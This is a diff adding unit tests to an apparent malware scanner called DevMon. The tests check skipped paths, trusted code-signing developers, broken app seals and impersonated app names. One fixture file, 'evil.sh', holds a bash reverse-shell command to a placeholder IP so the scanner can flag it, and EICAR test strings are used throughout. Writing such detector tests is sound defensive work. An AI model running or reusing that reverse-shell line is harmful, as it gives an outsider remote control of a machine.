@@ -21,7 +21,7 @@ function freshDownloads(files) {
 const scan = async (kind, p) => { const r = await S.startFileScan(kind, p); assert.ok(r.ok, r.msg); return S.waitFileScan(); };
 const found = (v) => v.found.map((f) => `${path.relative(DL, f.path)}:${f.rule}`).sort();
 
-test.beforeEach(() => { linuxHooks(); S.forgetScanCache(); S.getConfig().scanExclusions = []; }); // one test marks EICAR's hash as a false positive
+test.beforeEach(() => { linuxHooks(); S.forgetScanCache(); Object.assign(S.getConfig(), { scanExclusions: [], scanSkip: [], scanTrustDevs: [] }); }); // one test marks EICAR's hash as a false positive
 
 test("DevMon's state folder is private, and so is the quarantine", () => {
   assert.strictEqual(fs.statSync(S.STATE_DIR).mode & 0o077, 0);
@@ -289,4 +289,70 @@ test('quarantine refuses hard-linked files and incidents that are not open', asy
 test("DevMon's new state files are git-ignored (older installs keep state in the checkout)", () => {
   const gi = fs.readFileSync(path.join(H.ROOT, '.gitignore'), 'utf8');
   for (const f of ['incidents.jsonl', 'incidents.head', 'scan-cache.json', 'quarantine/']) assert.ok(gi.split('\n').some((l) => l.trim() === f || l.trim() === '/' + f), f);
+});
+
+// ---------- skipped paths and trusted developers ----------
+test('a skipped folder or file is left out of automatic scans, and still checked when you scan it on purpose', async () => {
+  freshDownloads({ 'big/e.com': EICAR, 'one.com': EICAR, 'kept.com': EICAR });
+  assert.ok(S.setScanSkip('~/Downloads/big').ok);
+  assert.ok(S.setScanSkip(path.join(DL, 'one.com')).ok);
+  assert.deepStrictEqual(S.fileScanView().exclusions.skip, ['~/Downloads/big', '~/Downloads/one.com']);
+  const v = await scan('downloads');
+  assert.deepStrictEqual([...new Set(found(v).map((x) => x.split(':')[0]))], ['kept.com']);
+  assert.match(v.notChecked, /2 paths you chose to skip/);
+  const aimed = await scan('folder', path.join(DL, 'big'));
+  assert.ok(aimed.found.some((f) => f.rule === 'EICAR_Test_File'), 'a scan you point at it reads it');
+  assert.ok(S.setScanSkip('~/Downloads/big', true).ok);
+  assert.ok(found(await scan('downloads')).includes('big/e.com:EICAR_Test_File'));
+});
+
+test('skipping refuses what would hide too much, and paths that are not there', () => {
+  for (const p of ['/', '~', HOME, path.dirname(HOME), '/Applications', 'Downloads', '~/Downloads/../..', '~/nope-not-here', ''])
+    assert.strictEqual(S.setScanSkip(p).ok, false, p);
+  assert.strictEqual(S.setScanSkip('~/Downloads', true).ok, false, 'removing what is not skipped');
+});
+
+const goodApp = () => freshDownloads({ 'Good.app/Contents/MacOS/Good': machO('x'), 'Good.app/Contents/Resources/evil.sh': '#!/bin/bash\nbash -i >& /dev/tcp/198.51.100.7/4444 0>&1\n' });
+const GOOD_SIG = 'Executable=x\nAuthority=Developer ID Application: Good Corp (GOOD123456)\nTeamIdentifier=GOOD123456\n';
+
+test('trusting a developer drops findings in their intact apps, and closes the open ones', async () => {
+  goodApp();
+  Object.assign(S._scanHooks, { platform: 'darwin', xattr: async () => null, codesign: async (f) => (f.endsWith('Good.app') ? GOOD_SIG : 'x: code object is not signed at all'), verify: async () => ({ ok: true }) });
+  const v = await scan('downloads');
+  const rs = v.found.find((f) => f.rule === 'Reverse_Shell');
+  assert.strictEqual(rs.team, 'GOOD123456');
+  const r = S.setTrustDev(rs.incident);
+  assert.ok(r.ok, r.msg);
+  assert.deepStrictEqual(S.fileScanView().exclusions.devs, [{ team: 'GOOD123456', name: 'Good Corp' }]);
+  assert.strictEqual(S.incidentsView().items.find((i) => i.id === rs.incident).status, 'false-positive');
+  assert.deepStrictEqual((await scan('downloads')).found, []);
+  assert.ok(S.setTrustDev(null, 'GOOD123456').ok);
+  assert.ok((await scan('downloads')).found.some((f) => f.rule === 'Reverse_Shell'), 'checked again once you stop trusting them');
+});
+
+test("a trusted developer's app is still flagged once its seal is broken", async () => {
+  goodApp();
+  S.getConfig().scanTrustDevs = [{ team: 'GOOD123456', name: 'Good Corp' }];
+  Object.assign(S._scanHooks, { platform: 'darwin', xattr: async () => null, codesign: async (f) => (f.endsWith('Good.app') ? GOOD_SIG : 'x: code object is not signed at all'),
+    verify: async () => ({ ok: false, err: 'Good.app: a sealed resource is missing or invalid' }) });
+  const v = await scan('downloads');
+  assert.ok(v.found.some((f) => f.rule === 'Signature_Broken'));
+  assert.ok(v.found.every((f) => !f.team), 'nothing to trust on a broken seal');
+});
+
+test("trust never excuses an app named like another company's", async () => {
+  freshDownloads({ 'Google Chrome.app/Contents/MacOS/Google Chrome': machO('x') });
+  Object.assign(S._scanHooks, { platform: 'darwin', xattr: async () => null, verify: async () => ({ ok: true }),
+    codesign: async () => 'Executable=x\nAuthority=Developer ID Application: Totally Google (ABCDE12345)\nTeamIdentifier=ABCDE12345\n' });
+  const v = await scan('downloads');
+  const fake = v.found.find((f) => f.rule === 'Impersonates_Known_App');
+  assert.ok(fake); assert.strictEqual(fake.team, undefined, 'no "Trust this developer" button on it');
+  assert.strictEqual(S.setTrustDev(fake.incident).ok, false);
+  S.getConfig().scanTrustDevs = [{ team: 'ABCDE12345', name: 'Totally Google' }]; S.forgetScanCache();
+  assert.ok((await scan('downloads')).found.some((f) => f.rule === 'Impersonates_Known_App'), 'even when that team is trusted');
+});
+
+test('a developer can only be trusted from a finding, never by a typed id', () => {
+  assert.strictEqual(S.setTrustDev('inc-nope').ok, false);
+  assert.strictEqual(S.setTrustDev(null, 'NOTTRUSTED').ok, false);
 });
